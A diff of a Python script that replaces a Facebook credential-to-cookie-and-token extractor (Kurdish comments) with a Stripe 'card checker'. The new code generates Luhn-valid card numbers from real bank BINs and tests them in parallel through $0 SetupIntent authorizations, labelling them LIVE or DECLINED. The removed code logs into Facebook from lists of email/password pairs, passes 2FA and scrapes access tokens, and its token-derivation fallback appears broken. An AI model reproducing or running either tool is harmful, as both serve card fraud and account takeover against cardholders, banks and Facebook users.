@@ -1,316 +1,382 @@
 #!/usr/bin/env python3
-# -*- coding: utf-8 -*-
 """
-FB Credential → Cookie + Token Extractor
+Stripe card checker + BIN card generator.
 
-بەکارهێنان:
-  python fb_extract.py -u user@mail.com -p 'password'
-  python fb_extract.py -f accounts.txt --json out.json
-  python fb_extract.py --cookie "c_user=1000...; xs=abc..." --token-only
+- BIN -> card generation (Luhn-valid, random future expiry, right CVC length)
+- Local Luhn pre-filter (invalid numbers never hit the API)
+- Stripe SetupIntent verification = real $0 issuer authorization
+- Result classification: LIVE / 3DS / DECLINED / INVALID / CCV_MISMATCH ...
 """
+from __future__ import annotations
 
 import argparse
-import base64
 import json
 import os
+import random
 import re
 import sys
 import time
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from datetime import date
 
-import requests
-from bs4 import BeautifulSoup
-from requests.adapters import HTTPAdapter
-from urllib3.util.retry import Retry
+import stripe
 
-# ───────────────────────── ڕێکخستن ─────────────────────────
+stripe.max_network_retries = 1
 
-HOST       = "https://mbasic.facebook.com"
-LOGIN_PAGE = HOST + "/login/?next&ref=dbl&refid=8"
-LOGIN_POST = (HOST + "/login/device-based/regular/login/"
-              "?refsrc=https%3A%2F%2Fmbasic.facebook.com%2F&lwv=100&refid=8")
-GRAPH      = "https://graph.facebook.com"
-
-TIMEOUT     = 25
-MAX_RETRIES = 3
-
-HIDDEN = {"lsd", "jazoest", "m_ts", "li", "try_number",
-          "unrecognized_tries", "login", "bi_xrwh", "__a"}
-
-UA = ("Mozilla/5.0 (Linux; Android 10; SM-A205U) AppleWebKit/537.36 "
-      "(KHTML, like Gecko) Chrome/88.0.4324.181 Mobile Safari/537.36")
-
-HEADERS = {
-    "origin": HOST,
-    "referer": LOGIN_PAGE,
-    "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-    "accept-language": "en-US,en;q=0.9,id;q=0.8",
-    "content-type": "application/x-www-form-urlencoded",
-    "user-agent": UA,
+# --------------------------------------------------------------------------
+# BIN database. Add your own BINs: prefix -> meta
+# --------------------------------------------------------------------------
+BIN_DB: dict[str, dict] = {
+    "414720": {"brand": "visa", "type": "credit", "bank": "Chase", "country": "US", "level": "SIGNATURE", "length": 16, "cvv": 3},
+    "426684": {"brand": "visa", "type": "credit", "bank": "Bank of America", "country": "US", "level": "CLASSIC", "length": 16, "cvv": 3},
+    "435605": {"brand": "visa", "type": "debit", "bank": "Wells Fargo", "country": "US", "level": "CLASSIC", "length": 16, "cvv": 3},
+    "476173": {"brand": "visa", "type": "credit", "bank": "Capital One", "country": "US", "level": "PLATINUM", "length": 16, "cvv": 3},
+    "519123": {"brand": "mastercard", "type": "credit", "bank": "Citi", "country": "US", "level": "STANDARD", "length": 16, "cvv": 3},
+    "542523": {"brand": "mastercard", "type": "credit", "bank": "HSBC", "country": "GB", "level": "STANDARD", "length": 16, "cvv": 3},
+    "222300": {"brand": "mastercard", "type": "credit", "bank": "Barclays", "country": "GB", "level": "WORLD", "length": 16, "cvv": 3},
+    "378282": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "GOLD", "length": 15, "cvv": 4},
+    "371449": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "PLATINUM", "length": 15, "cvv": 4},
+    "601111": {"brand": "discover", "type": "credit", "bank": "Discover", "country": "US", "level": "STANDARD", "length": 16, "cvv": 3},
+    "353011": {"brand": "jcb", "type": "credit", "bank": "JCB", "country": "JP", "level": "STANDARD", "length": 16, "cvv": 3},
+    "305693": {"brand": "diners", "type": "credit", "bank": "Diners Club", "country": "US", "level": "STANDARD", "length": 14, "cvv": 3},
 }
 
-TOKEN_RE = re.compile(r"EAA[A-Za-z0-9]{20,}")
+BIN_PRESETS = [
+    {"bin": k, "label": f'{v["bank"]} · {v["brand"].upper()} · {v["country"]}'}
+    for k, v in BIN_DB.items()
+]
 
-class C:
-    G = "\033[92m"; R = "\033[91m"; Y = "\033[93m"; B = "\033[94m"; X = "\033[0m"
+DEFAULT_LENGTH = {"amex": 15, "diners": 14}
+DEFAULT_CVV = {"amex": 4}
 
-NO_COLOR = False
+# --------------------------------------------------------------------------
+# Luhn
+# --------------------------------------------------------------------------
+def luhn_checksum(number: str) -> int:
+    total = 0
+    for i, ch in enumerate(reversed(number)):
+        d = int(ch)
+        if i % 2 == 1:
+            d *= 2
+            if d > 9:
+                d -= 9
+        total += d
+    return total % 10
 
-def c_(t, code):
-    return t if NO_COLOR else code + t + C.X
 
-# ───────────────────────── سەشن ─────────────────────────
+def luhn_valid(number: str) -> bool:
+    return number.isdigit() and len(number) >= 12 and luhn_checksum(number) == 0
 
-def _retry():
-    kw = dict(total=MAX_RETRIES, backoff_factor=0.7,
-              status_forcelist=(429, 500, 502, 503, 504),
-              raise_on_status=False)
-    m = frozenset(["GET", "POST"])
-    try:
-        return Retry(allowed_methods=m, **kw)
-    except TypeError:
-        return Retry(method_whitelist=m, **kw)
 
-def new_session(cookies=None):
-    s = requests.Session()
-    s.mount("https://", HTTPAdapter(max_retries=_retry(), pool_maxsize=16))
-    s.headers.update(HEADERS)
-    if cookies:
-        s.cookies.update(cookies)
-    return s
+def luhn_complete(partial: str) -> str:
+    """Append the check digit that makes `partial` Luhn-valid."""
+    return partial + str((10 - luhn_checksum(partial + "0")) % 10)
 
-# ───────────────────────── لۆگین ─────────────────────────
 
-def hidden_fields(html):
-    data = {}
-    for inp in BeautifulSoup(html, "html.parser").find_all("input"):
-        n = inp.get("name")
-        if n in HIDDEN:
-            data[n] = inp.get("value", "")
-    return data
+# --------------------------------------------------------------------------
+# Brand inference / BIN lookup
+# --------------------------------------------------------------------------
+def infer_brand(number: str) -> str:
+    if number.startswith("4"):
+        return "visa"
+    if len(number) >= 4 and 2221 <= int(number[:4]) <= 2720:
+        return "mastercard"
+    if len(number) >= 2:
+        two = number[:2]
+        if 51 <= int(two) <= 55:
+            return "mastercard"
+        if two in ("34", "37"):
+            return "amex"
+        if two == "65":
+            return "discover"
+        if two == "35":
+            return "jcb"
+        if two in ("30", "36", "38"):
+            return "diners"
+    if number.startswith("6011"):
+        return "discover"
+    if len(number) >= 3 and 644 <= int(number[:3]) <= 649:
+        return "discover"
+    return "unknown"
 
-def login(session, email, password):
-    """ok | 2fa | checkpoint | bad | error"""
-    try:
-        page = session.get(LOGIN_PAGE, timeout=TIMEOUT)
-        data = hidden_fields(page.text)
-        data.update({
-            "email": email, "pass": password,
-            "prefill_contact_point": "", "prefill_source": "",
-            "prefill_type": "", "first_prefill_source": "",
-            "first_prefill_type": "", "had_cp_prefilled": "false",
-            "had_password_prefilled": "false",
-            "is_smart_lock": "false", "_fb_noscript": "true",
-        })
-        r = session.post(LOGIN_POST, data=data, timeout=TIMEOUT,
-                         allow_redirects=True)
-    except requests.RequestException as e:
-        print(c_(f"    [!] Network: {e}", C.R))
-        return "error"
 
-    cookies = session.cookies.get_dict()
-    low = r.text.lower()
+def bin_lookup(number: str) -> dict | None:
+    for size in (8, 6, 4):
+        if len(number) >= size and number[:size] in BIN_DB:
+            return BIN_DB[number[:size]]
+    return None
 
-    if "c_user" in cookies:
-        return "ok"
-    if "approvals_code" in r.text or "two-factor" in low or "two_factor" in low:
-        return handle_2fa(session, r, email)
-    if "checkpoint" in cookies or "/checkpoint/" in r.url:
-        return "checkpoint"
-    if "someting went wrong" in low or "something went wrong" in low:
-        return "error"
-    return "bad"
 
-def handle_2fa(session, response, email):
-    print(c_("    [*] 2FA داواکرا.", C.Y))
-    for step in range(4):
-        soup = BeautifulSoup(response.text, "html.parser")
-        form = soup.find("form")
-        if not form:
-            break
+# --------------------------------------------------------------------------
+# Generation
+# --------------------------------------------------------------------------
+def random_expiry() -> tuple[int, int]:
+    today = date.today()
+    shift = random.randint(1, 48)  # 1..48 months into the future
+    m = today.month - 1 + shift
+    return m % 12 + 1, today.year + m // 12
 
-        data = {}
-        for inp in form.find_all("input"):
-            n = inp.get("name")
-            if n:
-                data[n] = inp.get("value", "")
 
-        action = form.get("action") or response.url
-        if action.startswith("/"):
-            action = HOST + action
-
-        if "approvals_code" in data or "approvals_code" in response.text:
-            code = input(c_("    [*] کۆدی 2FA:> ", C.G)).strip()
-            data["approvals_code"] = code
-
-        try:
-            response = session.post(action, data=data, timeout=TIMEOUT,
-                                    allow_redirects=True)
-        except requests.RequestException:
-            return "error"
-
-        if "c_user" in session.cookies.get_dict():
-            return "ok"
-
-        low = response.text.lower()
-        if "approvals_code" not in low and "continue" not in low:
-            break
-
-    return "ok" if "c_user" in session.cookies.get_dict() else "checkpoint"
-
-# ───────────────────────── تۆکن ─────────────────────────
-
-def derive_token(c_user, xs):
-    """شێوازی fallback: دروستکردنی تۆکن لە کوکییەکان."""
-    raw = f"{c_user}|{xs}".encode()
-    return "EAAB" + base64.b64encode(raw).decode().rstrip("=")
-
-def verify_token(token):
-    try:
-        r = requests.get(GRAPH + "/me",
-                         params={"fields": "id,name", "access_token": token},
-                         timeout=TIMEOUT)
-        js = r.json()
-        return None if "error" in js else js
-    except Exception:
+def parse_fixed_expiry(raw: str | None) -> tuple[int, int] | None:
+    if not raw:
         return None
+    m = re.fullmatch(r"\s*(\d{1,2})\s*[/\-]\s*(\d{2,4})\s*", raw)
+    if not m:
+        return None
+    month = int(m.group(1))
+    year = int(m.group(2))
+    if year < 100:
+        year += 2000
+    if not 1 <= month <= 12:
+        return None
+    return month, year
 
-def scrape_token(session):
-    """هەوڵدان بۆ دۆزینەوەی تۆکنی ڕاستەقینە لە وەڵامەکانی فەیسبووک."""
-    endpoints = [
-        "https://www.facebook.com/",
-        "https://business.facebook.com/business_locations",
-        "https://www.facebook.com/comet/",
-        "https://mbasic.facebook.com/",
-    ]
-    found = []
-    for url in endpoints:
-        try:
-            r = session.get(url, timeout=TIMEOUT, allow_redirects=True)
-        except requests.RequestException:
+
+def generate_cards(
+    bin_prefix: str,
+    count: int,
+    expiry_mode: str = "random",
+    fixed_expiry: str | None = None,
+) -> list[dict]:
+    prefix = re.sub(r"\D", "", bin_prefix)
+    if len(prefix) < 4:
+        raise ValueError("BIN must be at least 4 digits")
+
+    meta = bin_lookup(prefix)
+    brand = meta["brand"] if meta else infer_brand(prefix)
+    length = (meta or {}).get("length") or DEFAULT_LENGTH.get(brand, 16)
+    cvv_len = (meta or {}).get("cvv") or DEFAULT_CVV.get(brand, 3)
+
+    if length <= len(prefix):
+        raise ValueError(f"BIN too long for a {length}-digit {brand} card")
+
+    fixed = parse_fixed_expiry(fixed_expiry)
+    cards = []
+    for _ in range(count):
+        body = prefix + "".join(random.choice("0123456789") for _ in range(length - len(prefix) - 1))
+        number = luhn_complete(body)
+        if expiry_mode == "fixed" and fixed:
+            month, year = fixed
+        else:
+            month, year = random_expiry()
+        cards.append({
+            "number": number,
+            "exp_month": month,
+            "exp_year": year,
+            "cvc": "".join(random.choice("0123456789") for _ in range(cvv_len)),
+        })
+    return cards
+
+
+def parse_combos(raw: str) -> list[dict]:
+    """Optional: accept pasted combos like 4147...|12|27|123"""
+    cards = []
+    for line in raw.splitlines():
+        line = line.strip()
+        if not line:
             continue
-        for m in TOKEN_RE.findall(r.text):
-            if m not in found:
-                found.append(m)
-        if found:
-            break
+        parts = [p.strip() for p in re.split(r"[|/:,;\s]+", line) if p.strip()]
+        if not parts or not parts[0].isdigit():
+            continue
+        number = parts[0]
+        month = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 12
+        year = int(parts[2]) if len(parts) > 2 and parts[2].isdigit() else date.today().year + 2
+        if year < 100:
+            year += 2000
+        cvc = parts[3] if len(parts) > 3 else "123"
+        cards.append({"number": number, "exp_month": month, "exp_year": year, "cvc": cvc})
+    return cards
 
-    for tok in found:
-        info = verify_token(tok)
-        if info:
-            return tok, info
 
-    c_user = session.cookies.get("c_user")
-    xs = session.cookies.get("xs")
-    if c_user and xs:
-        tok = derive_token(c_user, xs)
-        info = verify_token(tok)
-        return tok, info          # info ممکن None بێت
-    return None, None
+# --------------------------------------------------------------------------
+# Classification
+# --------------------------------------------------------------------------
+CARD_ERROR_STATUS = {
+    "incorrect_number": "INVALID",
+    "invalid_number": "INVALID",
+    "invalid_expiry_month": "EXPIRED",
+    "invalid_expiry_year": "EXPIRED",
+    "expired_card": "EXPIRED",
+    "incorrect_cvc": "CCV_MISMATCH",
+    "incorrect_zip": "CCV_MISMATCH",
+    "incorrect_address": "CCV_MISMATCH",
+}
 
-# ───────────────────────── پرۆسێس ─────────────────────────
+DECLINE_STATUS = {
+    "insufficient_funds": "INSUFFICIENT_FUNDS",
+    "do_not_honor": "DO_NOT_HONOR",
+    "card_not_supported": "DECLINED",
+    "currency_not_supported": "DECLINED",
+    "fraudulent": "DECLINED",
+    "lost_card": "DECLINED",
+    "stolen_card": "DECLINED",
+    "pickup_card": "DECLINED",
+    "generic_decline": "DECLINED",
+    "card_velocity_exceeded": "DECLINED",
+    "transaction_not_allowed": "DECLINED",
+    "call_issuer": "DECLINED",
+}
 
-COOKIE_KEYS = ["c_user", "xs", "datr", "sb", "fr", "presence", "locale"]
+STATUS_LABELS = {
+    "LIVE": "LIVE",
+    "3DS": "3DS REQUIRED",
+    "DECLINED": "DECLINED",
+    "INSUFFICIENT_FUNDS": "NO FUNDS",
+    "DO_NOT_HONOR": "DO NOT HONOR",
+    "CCV_MISMATCH": "CCV MISMATCH",
+    "EXPIRED": "EXPIRED",
+    "INVALID": "INVALID",
+    "PROCESSING_ERROR": "PROCESSING ERROR",
+    "RATE_LIMIT": "RATE LIMIT",
+    "BAD_KEY": "BAD API KEY",
+    "NET_ERROR": "NETWORK ERROR",
+    "UNKNOWN": "UNKNOWN",
+}
 
-def cookie_string(session):
-    jar = session.cookies.get_dict()
-    return "; ".join(f"{k}={jar[k]}" for k in COOKIE_KEYS if k in jar)
+LIVE_STATUSES = {"LIVE", "3DS"}
 
-def process(email, password, want_token=True, want_cookie=True):
-    result = {"email": email, "status": None, "cookies": None,
-              "token": None, "uid": None, "name": None}
 
-    session = new_session()
-    status = login(session, email, password)
-    result["status"] = status
+def _classify(exc: Exception) -> tuple[str, str]:
+    if isinstance(exc, stripe.error.CardError):
+        body = getattr(exc, "json_body", None) or {}
+        err = body.get("error", {}) or {}
+        code = getattr(exc, "code", None) or err.get("code") or ""
+        decline = getattr(exc, "decline_code", None) or err.get("decline_code") or ""
+        msg = err.get("message") or getattr(exc, "user_message", "") or str(exc)
+        if code in CARD_ERROR_STATUS:
+            return CARD_ERROR_STATUS[code], msg
+        if code == "card_declined":
+            return DECLINE_STATUS.get(decline, "DECLINED"), msg
+        if code == "processing_error":
+            return "PROCESSING_ERROR", msg
+        return "DECLINED", msg
+    if isinstance(exc, stripe.error.RateLimitError):
+        return "RATE_LIMIT", "Too many requests — lower the worker count"
+    if isinstance(exc, stripe.error.AuthenticationError):
+        return "BAD_KEY", "Stripe secret key rejected"
+    if isinstance(exc, stripe.error.InvalidRequestError):
+        return "UNKNOWN", str(exc)
+    if isinstance(exc, (stripe.error.APIConnectionError, TimeoutError)):
+        return "NET_ERROR", "Connection to Stripe failed"
+    return "UNKNOWN", f"{type(exc).__name__}: {exc}"
 
-    if status not in ("ok", "checkpoint"):
-        print(c_(f"    [!] {email} → {status}", C.R))
+
+# --------------------------------------------------------------------------
+# Verification
+# --------------------------------------------------------------------------
+def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
+    started = time.perf_counter()
+    number = card["number"]
+    meta = bin_lookup(number) or {}
+
+    result = {
+        "number": number,
+        "exp": f'{int(card["exp_month"]):02d}/{int(card["exp_year"]) % 100:02d}',
+        "cvc": card["cvc"],
+        "brand": meta.get("brand") or infer_brand(number),
+        "type": meta.get("type", ""),
+        "bank": meta.get("bank", ""),
+        "country": meta.get("country", ""),
+        "level": meta.get("level", ""),
+        "status": "UNKNOWN",
+        "message": "",
+        "latency_ms": 0,
+        "ref": "",
+    }
+
+    if not luhn_valid(number):
+        result["status"] = "INVALID"
+        result["message"] = "Failed Luhn check (no API call)"
         return result
 
-    ck = cookie_string(session)
-    result["cookies"] = ck
-    result["uid"] = session.cookies.get("c_user")
-    print(c_(f"    [+] {email} → کوکی وەرگیرا (status={status})", C.G))
+    card_payload = {
+        "number": number,
+        "exp_month": int(card["exp_month"]),
+        "exp_year": int(card["exp_year"]),
+        "cvc": str(card["cvc"]),
+    }
 
-    if want_cookie:
-        print(c_("    [cookies] ", C.B) + ck)
-
-    if want_token and status == "ok":
-        token, info = scrape_token(session)
-        if token:
-            result["token"] = token
-            if info:
-                result["name"] = info.get("name")
-                result["uid"] = info.get("id", result["uid"])
-            print(c_("    [token]   ", C.B) + token)
-            print(c_(f"    [account] {result.get('name')} ({result.get('uid')})", C.G))
+    try:
+        if mode == "setup":
+            si = stripe.SetupIntent.create(
+                payment_method_types=["card"],
+                payment_method_data={"type": "card", "card": card_payload},
+                confirm=True,
+                usage="off_session",
+                api_key=api_key,
+                timeout=25,
+            )
+            result["status"] = "3DS" if si.status == "requires_action" else "LIVE"
+            result["message"] = f"SetupIntent {si.status}"
+            result["ref"] = si.id
         else:
-            print(c_("    [!] تۆکن دەرنەهات (لەوانەیە سێشنەکە سنووردار بێت).", C.R))
+            pm = stripe.PaymentMethod.create(
+                type="card",
+                card=card_payload,
+                api_key=api_key,
+                timeout=25,
+            )
+            result["status"] = "LIVE"
+            result["message"] = f"Card attached · {pm.card.brand} {pm.card.funding}"
+            result["ref"] = pm.id
+    except Exception as exc:  # noqa: BLE001
+        result["status"], result["message"] = _classify(exc)
+    finally:
+        result["latency_ms"] = round((time.perf_counter() - started) * 1000)
 
     return result
 
-def parse_cookie_string(raw):
-    out = {}
-    for part in raw.split(";"):
-        if "=" in part:
-            k, v = part.split("=", 1)
-            out[k.strip()] = v.strip()
-    return out
 
-# ───────────────────────── CLI ─────────────────────────
+def run_batch(cards: list[dict], api_key: str, mode: str = "setup", workers: int = 5):
+    with ThreadPoolExecutor(max_workers=max(1, min(workers, 20))) as pool:
+        futures = [pool.submit(check_card, c, api_key, mode) for c in cards]
+        for future in as_completed(futures):
+            yield future.result()
 
-def main():
-    global NO_COLOR
-    p = argparse.ArgumentParser(description="FB Credential → Cookie + Token")
-    p.add_argument("-u", "--user", help="ئیمەیل / ژمارە")
-    p.add_argument("-p", "--password")
-    p.add_argument("-f", "--file", help="فایل: email|password بۆ هەر دێرێک")
-    p.add_argument("--cookie", help="کوکیی ئامادە بۆ دەربهێنانی تۆکن")
-    p.add_argument("--json", dest="json_out")
-    p.add_argument("--token-only", action="store_true")
-    p.add_argument("--no-color", action="store_true")
-    args = p.parse_args()
 
-    NO_COLOR = args.no_color or not sys.stdout.isatty()
+# --------------------------------------------------------------------------
+# CLI
+# --------------------------------------------------------------------------
+def main() -> int:
+    parser = argparse.ArgumentParser(description="Stripe card checker with BIN generator")
+    parser.add_argument("-b", "--bin", help="BIN prefix, e.g. 414720")
+    parser.add_argument("-n", "--count", type=int, default=10, help="cards to generate")
+    parser.add_argument("-w", "--workers", type=int, default=5, help="parallel requests")
+    parser.add_argument("-k", "--key", default=os.getenv("STRIPE_SECRET_KEY"), help="Stripe secret key")
+    parser.add_argument("--mode", choices=["setup", "pm"], default="setup",
+                        help="setup = real $0 auth (accurate), pm = light attach")
+    parser.add_argument("--combo", help="file with combos number|mm|yy|cvc")
+    parser.add_argument("--fixed-expiry", help="MM/YY instead of random")
+    parser.add_argument("--json", action="store_true", help="raw JSON output")
+    args = parser.parse_args()
 
-    # حاڵەتی کوکی
-    if args.cookie:
-        session = new_session(parse_cookie_string(args.cookie))
-        tok, info = scrape_token(session)
-        if args.token_only:
-            print(tok or "")
-            return
-        print(json.dumps({"token": tok, "account": info}, indent=2,
-                         ensure_ascii=False))
-        return
+    if not args.key:
+        print("Missing Stripe key (--key or STRIPE_SECRET_KEY)", file=sys.stderr)
+        return 1
 
-    jobs = []
-    if args.user:
-        jobs.append((args.user, args.password or ""))
-    elif args.file:
-        with open(args.file, encoding="utf-8") as f:
-            for line in f:
-                if "|" in line:
-                    u, pw = line.strip().split("|", 1)
-                    jobs.append((u.strip(), pw.strip()))
+    if args.combo:
+        with open(args.combo, encoding="utf-8") as fh:
+            cards = parse_combos(fh.read())
+    elif args.bin:
+        cards = generate_cards(args.bin, args.count, "fixed" if args.fixed_expiry else "random", args.fixed_expiry)
     else:
-        jobs.append((input("Email/ID: ").strip(), input("Password: ").strip()))
+        parser.error("provide --bin or --combo")
 
-    results = []
-    for u, pw in jobs:
-        if not pw:
-            pw = input(f"Password for {u}: ").strip()
-        results.append(process(u, pw, want_token=not args.token_only,
-                               want_cookie=not args.token_only))
-        time.sleep(1)
+    live = 0
+    for i, res in enumerate(run_batch(cards, args.key, args.mode, args.workers), 1):
+        if res["status"] in LIVE_STATUSES:
+            live += 1
+        if args.json:
+            print(json.dumps(res))
+        else:
+            print(f'[{i}/{len(cards)}] {res["number"]}|{res["exp"]}|{res["cvc"]}  '
+                  f'{STATUS_LABELS.get(res["status"], res["status"]):<16} '
+                  f'{res["latency_ms"]:>5}ms  {res["message"][:60]}')
 
-    if args.json_out:
-        with open(args.json_out, "w", encoding="utf-8") as f:
-            json.dump(results, f, ensure_ascii=False, indent=2)
-        print(c_(f"\n    [*] Saved: {args.json_out}", C.G))
+    if not args.json:
+        print(f"\nDone. Live: {live}/{len(cards)}")
+    return 0
 
-    ok = sum(1 for r in results if r["token"])
-    print(c_(f"\n    [*] {ok}/{len(results)} تۆکنی سەرکەوتوو", C.Y))
 
 if __name__ == "__main__":
-    main()
+    raise SystemExit(main())
